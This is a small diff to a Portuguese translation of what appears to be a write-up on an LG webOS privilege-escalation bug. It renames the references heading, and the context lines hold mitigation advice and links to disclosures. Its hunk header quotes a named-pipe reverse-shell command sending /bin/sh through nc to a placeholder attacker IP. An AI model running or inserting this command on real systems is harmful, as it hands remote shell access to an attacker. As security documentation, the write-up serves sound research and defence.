@@ -70,7 +70,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 - Esta classe de bugs surge ao confiar em valores derivados do estado do cliente sem privilégios (TIDs) e vinculá-los a signal handlers ou lógica privilegiados.<sup>[[1]](#references)</sup>
 - Reforce a segurança impondo credenciais no socket, validando os formatos das mensagens e desacoplando operações privilegiadas de identificadores de thread fornecidos externamente.
 
-## References
+## <span class="translation-source-anchor" id="references"></span>Referências
 
 - [1] [Jailbreak do webOS por diversão (apenas por diversão)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [Path Traversal, Authentication Bypass e tomada completa do dispositivo em LG WebOS TV (SSD Disclosure)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
